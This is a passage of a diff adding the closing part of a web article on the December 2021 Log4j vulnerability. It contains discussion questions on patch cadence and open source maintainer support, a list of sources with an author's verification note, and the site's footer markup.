+<li>Your team patched to 2.15.0 on day one. Three days later 2.16.0
+ships, then 2.17.0. What in your build and deploy process would make the
+second and third rounds fast, or slow?</li>
+<li>Which open source projects does your company depend on most heavily,
+and how many maintainers do they have? What would supporting them look
+like in practice?</li>
+</ol>
+<h2 id="sources">Sources</h2>
+<ul>
+<li>Cyber Safety Review Board, “Review of the December 2021 Log4j
+Event”, July 2022, and its key findings and recommendations summary.
+https://www.cisa.gov/sites/default/files/publications/CSRB-Report-on-Log4-July-11-2022_508.pdf</li>
+<li>Apache Logging Services, “Apache Log4j Security Vulnerabilities”
+(CVE details, affected and fixed versions).
+https://logging.apache.org/log4j/2.x/security.html</li>
+<li>John Graham-Cumming, “Inside the Log4j2 vulnerability
+(CVE-2021-44228)”, Cloudflare Blog, 10 December 2021.
+https://blog.cloudflare.com/inside-the-log4j2-vulnerability-cve-2021-44228</li>
+<li>Cloudflare Blog, post on exploitation of CVE-2021-44228 before
+public disclosure and the evolution of WAF evasion patterns, 14 December
+2021.
+https://blog.cloudflare.com/exploitation-of-cve-2021-44228-before-public-disclosure-and-evolution-of-waf-evasion-patterns</li>
+<li>Apache Software Foundation, “Apache Log4j CVEs” news post, December
+2021.</li>
+<li>CISA Log4j vulnerability guidance and affected-vendor list (GitHub),
+December 2021 onwards.</li>
+<li>OpenSSF and CycloneDX/SPDX documentation on SBOMs.</li>
+<li>Earlier readings on this site: software supply chain security,
+secrets management, mTLS and workload identity, progressive
+delivery.</li>
+</ul>
+<p><em>Verification note: the report date and reporter’s affiliation,
+fix commit dates, 33,000-hour figure, critical-infrastructure statement
+and “endemic” finding (CSRB report and summary); CVE severities,
+affected ranges and fixed versions (Apache security page); the lookup
+mechanism, LOG4J2-313 origin and JndiLookup removal command (Cloudflare
+explainer); and the pre-disclosure exploitation, request rates and
+evasion patterns (Cloudflare analysis) were checked today. The exact
+day-by-day dates of the 2.16.0, 2.17.0 and 2.17.1 releases, the
+formatMsgNoLookups history, Java’s trustURLCodebase default change,
+observed payload types, Minecraft details and the CSRB’s creation by
+executive order are from memory rather than re-checked today. The
+lessons are my synthesis.</em></p>
+
+        <div class="end-card">
+          <div style="display:flex;align-items:center;justify-content:space-between;gap:16px;flex-wrap:wrap"><div class="big">You reached the end.</div>
+          <button type="button" class="btn btn-solid" data-mark hidden><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12.5l4.5 4.5L19 7.5"/></svg><span>Mark as read</span></button></div>
+          <div class="chips" style="margin-top:14px"><span class="kicker" style="align-self:center;margin-right:4px">Filed under</span><a class="chip" href="/topics/case-study.html">Case Study</a><a class="chip" href="/topics/security.html">Security</a></div>
+          <div class="daynav"><a href="/reading/geospatial-indexing.html"><div class="kicker">← Older · Dec 27</div><div class="t">Geospatial indexing: geohash, S2, H3 and R-trees</div></a><a href="/news/"><div class="kicker">Also today →</div><div class="t">AI News: 15 stories</div></a></div>
+        </div>
+      </article>
+      <aside class="reader-aside"></aside>
+    </div>
+  </main>
+
+  <footer class="ftr"><div class="wrap">
+    <span class="name">The Daily Commit<span style="color:var(--accent)">.</span></span>
+    <span class="mono muted">Deep dives on how systems work, plus the AI news.</span>
+  </div></footer>
+  <script src="/site.js"></script>
+  <script data-goatcounter="https://shaktiss221.goatcounter.com/count" async src="https://gc.zgo.at/count.js"></script>
+</body>
+</html>
